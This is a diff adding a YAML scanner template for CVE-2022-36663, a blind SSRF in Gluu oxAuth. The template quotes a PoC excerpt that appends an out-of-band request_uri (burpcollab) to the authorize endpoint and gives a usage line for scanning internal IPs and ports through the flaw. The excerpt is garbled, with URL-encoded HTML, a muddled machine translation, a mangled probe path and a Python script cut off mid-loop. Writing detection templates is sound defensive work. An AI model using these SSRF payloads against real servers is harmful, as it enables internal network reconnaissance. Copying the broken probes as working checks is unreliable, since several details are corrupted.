@@ -1,0 +1,124 @@
+Id:
+VulnIde: 'vuln-Tss-5526'
+Name: 'CVE-2022-36663-gluu oxauth 服务端请求伪造（ssrf）'
+CVEId: 'CVE-2022-36663'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/oxauth/restv'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/return.htm?l&response_type=code&scope=openid+profile+email+user_name&nonce='
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      dnslog
+      oob
+      lark
+      feishu
+      webhook
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-918'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2022-36663-gluu oxauth 服务端请求伪造（ssrf）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#CVE—2022 — 36663 — PoC%3Cbr%3E
+  通过Gluu ILM盲ssref的内部网络扫描器%3C/p%3E
+  %3Cp%3EGluu ILM容易受到盲SSRF的攻击，可以利用它根据响应时间扫描内部网络以寻找开放端口。%3C/p%3E
+  %3Cp%3E%3Ca href="https://nvd.nist.gov/vuln/detail/CVE-2022-36663"%3Ehttps://nvd.nist.gov/vuln/detail/CVE-2022-36663%3C/a%3E%3C/p%3E
+  %3Cp%3E要检查目标是否容易受到攻击，请将&请求_uri=http://burpcollab`添加到&/oxauth/restv 1/authority &请求中，并对来自目标服务器的进入流量进行民意调查。%3Cbr%3E
+  #用途%3C/p%3E
+  %3Cp%3Epython3 CVE-2022-36663.py --url https://target --ip 10.10.10.10 --port 8080 --ar '/oxauth/restv1/authorize?client_id=<clientID>&redirect_uri=https://target.com/return.html&response_type=code&scope=openid+profile+email+user_name&nonce=<nonce>&acr_values=simple_password_auth&request_uri='%3C/p%3E
+  %3Cp%3EURL -Gluu ILM服务器URL%3C/p%3E
+  %3Cp%3EIP -您要扫描的内部IP地址或子网络%3C/p%3E
+  %3Cp%3EPort -您要扫描的内部端口%3C/p%3E
+  %3Cp%3EAR -授权请求URL以空请求_uri结尾%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240624/1719244696847163.png" alt="image"%3E%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  #!/usr/bin/python3
+  import sys
+  import argparse
+  import re
+  import ipaddress
+  import requests
+  from urllib.parse import unquote
+  from pyfiglet import Figlet
+  def AverageRT():
+   print('[+] Calculating reference time for unreachable hosts...\n')
+   for i
+  
+  【判定依据】目标发起外连或返回探测特征即判定。
+  【语料来源】xsssql（xsssql/aid-9527）
+Solution: |-
+  限制服务端可访问的目标与协议，禁用 file/gopher 等危险协议，出口侧限制主动外连。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109527
+  https://github.com/Qeisi/CVE-2022-36663-PoC
+  https://nvd.nist.gov/vuln/detail/CVE-2022-36663
+  https://nvd.nist.gov/vuln/detail/CVE-2022-36663%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2022-36663-gluu oxauth 服务端请求伪造（ssrf）
+    Description: |
+      【语料描述】CVE-2022-36663-gluu oxauth 服务端请求伪造（ssrf）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#CVE—2022 — 36663 — PoC%3Cbr%3E
+      通过Gluu ILM盲ssref的内部网络扫描器%3C/p%3E
+      %3Cp%3EGluu ILM容易受到盲SSRF的攻击，可以利用它根据响应时间扫描内部网络以寻找开放端口。%3C/p%3E
+      %3Cp%3E%3Ca href="https://nvd.nist.gov/vuln/detail/CVE-2022-36663"%3Ehttps://nvd.nist.gov/vuln/detail/CVE-2022-36663%3C/a%3E%3C/p%3E
+      %3Cp%3E要检查目标是否容易受到攻击，请将&请求_uri=http://burpcollab`添加到&/oxauth/restv 1/authority &请求中，并对来自目标服务器的进入流量进行民意调查。%3Cbr%3E
+      #用途%3C/p%3E
+      %3Cp%3Epython3 CVE-2022-36663.py --url https://target --ip 10.10.10.10 --port 8080 --ar '/oxauth/restv1/authorize?client_id=<clientID>&redirect_uri=https://target.com/return.html&response_type=code&scope=openid+profile+email+user_name&nonce=<nonce>&acr_values=simple_password_auth&request_uri='%3C/p%3E
+      %3Cp%3EURL -Gluu ILM服务器URL%3C/p%3E
+      %3Cp%3EIP -您要扫描的内部IP地址或子网络%3C/p%3E
+      %3Cp%3EPort -您要扫描的内部端口%3C/p%3E
+      %3Cp%3EAR -授权请求URL以空请求_uri结尾%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240624/1719244696847163.png" alt="image"%3E%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      #!/usr/bin/python3
+      import sys
+      import argparse
+      import re
+      import ipaddress
+      import requests
+      from urllib.parse import unquote
+      from pyfiglet import Figlet
+      def AverageRT():
+       print('[+] Calculating reference time for unreachable hosts...\n')
+       for i
+      
+      【判定依据】目标发起外连或返回探测特征即判定。
+      【语料来源】xsssql（xsssql/aid-9527）
+    Solution: |
+      限制服务端可访问的目标与协议，禁用 file/gopher 等危险协议，出口侧限制主动外连。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Server-Side Request Forgery (xsssql aid-9527)
+    Description: |
+      [Corpus] Server-Side Request Forgery in the component described by the article (aid-9527). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Restrict server-side destinations and protocols, block dangerous schemes such as file/gopher, and limit outbound egress.
+    AffectedProducts: ""
